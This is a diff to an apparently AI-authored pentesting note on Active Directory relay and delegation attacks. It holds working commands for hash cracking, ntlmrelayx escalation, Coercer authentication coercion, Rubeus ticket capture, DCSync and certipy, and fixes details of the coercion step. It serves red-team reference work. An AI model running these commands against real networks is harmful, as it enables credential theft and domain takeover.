@@ -97,6 +97,8 @@ hashcat -m 5600 hash.txt /usr/share/wordlists/rockyou.txt
 ### Relay to LDAP (RBCD)
 
 ```bash
+# SMB → LDAP normally fails on signing: needs HTTP coercion (WebClient) or an unpatched target with --remove-mic
+# See [[Tools/Lateral Movement/PetitPotam]] → What to do with the authentication
 # Terminal 1 — ntlmrelayx → LDAP
 ntlmrelayx.py -t ldap://dc01.domain.local -smb2support --delegate-access --escalate-user lowpriv
 
@@ -110,8 +112,8 @@ coercer coerce -t 192.168.1.50 -l KALI-IP -u user -p Password -d domain.local
 # On compromised host with unconstrained delegation:
 Rubeus.exe monitor /interval:5 /nowrap
 
-# Kali — coerce DC to authenticate to the compromised host
-coercer coerce -t dc01.domain.local -l COMPROMISED-IP -u user -p Password -d domain.local
+# Kali — coerce DC to authenticate to the compromised host (by NAME: an IP listener means NTLM, so no TGT)
+coercer coerce -t dc01.domain.local -l compromised.domain.local -u user -p Password -d domain.local
 
 # DC's TGT arrives in Rubeus monitor → import → DCSync
 Rubeus.exe ptt /ticket:<BASE64>
@@ -153,5 +155,5 @@ certipy auth -pfx dc01.pfx -dc-ip 192.168.1.1
 ---
 
 *Created: 2026-03-06*
-*Updated: 2026-08-28*
+*Updated: 2026-12-22*
 *Model: claude-opus-5*
